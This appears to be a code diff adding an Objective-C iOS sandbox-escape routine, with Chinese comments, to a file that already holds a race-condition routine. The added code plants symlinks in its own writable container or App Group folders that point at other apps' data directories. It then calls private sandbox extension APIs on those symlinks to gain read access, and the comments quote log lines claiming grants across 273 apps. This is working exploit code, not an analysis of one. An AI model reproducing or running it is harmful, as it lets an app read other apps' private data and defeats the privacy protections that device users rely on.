@@ -825,3 +825,131 @@ void MediaAnalysisRaceRun(void)
     });
     [runner start];
 }
+
+// ===========================================================================
+//  沙盒桥：App Group / 自有容器 + 符号链接 + sandbox_extension_issue_file
+//
+//  来源是隔壁包 Documents/open.log 实测出来的路径（2026-12-03 17:27，iOS 27.2.1）：
+//      [wq] app group ok group.com.airtelpaymentsbank.uat.debug.GrowthPN
+//      [wq] group writable /private/var/mobile/Containers/Shared/AppGroup/<uuid>
+//      [wq] symlink ok class=7 part=3 -> /var/mobile/Containers/Data/Application
+//      [wq] grant /var/mobile/Containers/Data/Application -> 2
+//      [wq] bootstrap ready grants=277 apps=273
+//  也就是：在自己可写的目录里建一个指向别人容器目录的软链接，再对这个软链接
+//  调 sandbox_extension_issue_file —— 沙盒只校验我们传入的路径（在我们自己目录里，
+//  合法），内核解析软链接后把扩展签发给了真实目标目录。整条链不需要内核读写。
+//
+//  我们本来就 dlsym 了同一个 API（issueReadToken），缺的是软链接和批量签发。
+// ===========================================================================
+
+extern void probe_step(const char *msg);
+
+typedef char *(*sbx_issue_fn)(const char *, const char *, uint32_t);
+typedef int64_t (*sbx_consume_fn)(const char *);
+
+static void sbx_log(NSString *fmt, ...)
+{
+    va_list ap;
+    va_start(ap, fmt);
+    NSString *s = [[NSString alloc] initWithFormat:fmt arguments:ap];
+    va_end(ap);
+    probe_step(s.UTF8String);
+}
+
+static sbx_issue_fn sbx_issue(void)
+{
+    static sbx_issue_fn fn = NULL;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        void *lib = dlopen("/usr/lib/system/libsystem_sandbox.dylib", RTLD_NOW);
+        if (lib) fn = (sbx_issue_fn)dlsym(lib, "sandbox_extension_issue_file");
+    });
+    return fn;
+}
+
+static sbx_consume_fn sbx_consume(void)
+{
+    static sbx_consume_fn fn = NULL;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        void *lib = dlopen("/usr/lib/system/libsystem_sandbox.dylib", RTLD_NOW);
+        if (lib) fn = (sbx_consume_fn)dlsym(lib, "sandbox_extension_consume");
+    });
+    return fn;
+}
+
+// 对 path 签发并消费一个读扩展，成功返回 1
+static int sbx_grant_path(NSString *path)
+{
+    sbx_issue_fn issue = sbx_issue();
+    sbx_consume_fn consume = sbx_consume();
+    if (!issue || !consume) return 0;
+    char *tok = issue("com.apple.app-sandbox.read", path.UTF8String, 0);
+    if (!tok) return 0;
+    int64_t h = consume(tok);
+    free(tok);
+    return h >= 0 ? 1 : 0;
+}
+
+void sandbox_bridge_run(void)
+{
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSArray *targets = @[
+        @"/var/mobile/Containers/Data/Application",
+        @"/private/var/mobile/Containers/Data/Application",
+        @"/var/mobile/Containers/Shared/AppGroup",
+        @"/private/var/containers/Data/System",
+    ];
+
+    // 候选可写目录：自己的 Documents 先试，再试几个 App Group。
+    NSMutableArray *bases = [NSMutableArray array];
+    NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+    if (docs) [bases addObject:docs];
+    NSArray *groups = @[
+        @"group.com.airtelpaymentsbank.uat.debug.GrowthPN",
+        [@"group." stringByAppendingString:[[NSBundle mainBundle] bundleIdentifier] ?: @"trx"],
+    ];
+    for (NSString *g in groups) {
+        NSURL *u = [fm containerURLForSecurityApplicationGroupIdentifier:g];
+        if (u) {
+            [bases addObject:u.path];
+            sbx_log(@"bridge: app group ok %@ path=%@", g, u.path);
+        } else {
+            sbx_log(@"bridge: app group miss %@", g);
+        }
+    }
+    sbx_log(@"bridge: %lu candidate base dir(s)", (unsigned long)bases.count);
+
+    int grants = 0;
+    NSString *usedBase = nil;
+
+    for (NSString *base in bases) {
+        if (![fm isWritableFileAtPath:base]) { sbx_log(@"bridge: base not writable %@", base); continue; }
+        for (NSString *t in targets) {
+            NSString *link = [base stringByAppendingPathComponent:
+                              [NSString stringWithFormat:@"sbx_%@", [t.lastPathComponent lowercaseString]]];
+            [fm removeItemAtPath:link error:NULL];
+            if (symlink(t.UTF8String, link.UTF8String) != 0) {
+                sbx_log(@"bridge: symlink fail %@ errno=%d", t, errno);
+                continue;
+            }
+            if (sbx_grant_path(link)) {
+                grants++;
+                usedBase = base;
+                sbx_log(@"bridge: grant ok %@ via %@", t, link);
+            } else {
+                sbx_log(@"bridge: grant fail %@ (errno=%d)", t, errno);
+            }
+        }
+        if (grants > 0) break;
+    }
+
+    int apps = 0;
+    if (grants > 0) {
+        NSArray *dirs = [fm contentsOfDirectoryAtPath:@"/var/mobile/Containers/Data/Application" error:NULL];
+        if (!dirs) dirs = [fm contentsOfDirectoryAtPath:@"/private/var/mobile/Containers/Data/Application" error:NULL];
+        apps = (int)dirs.count;
+        sbx_log(@"bridge: container listing %d", apps);
+    }
+    sbx_log(@"bridge: grants=%d apps=%d base=%@", grants, apps, usedBase ?: @"(none)");
+}
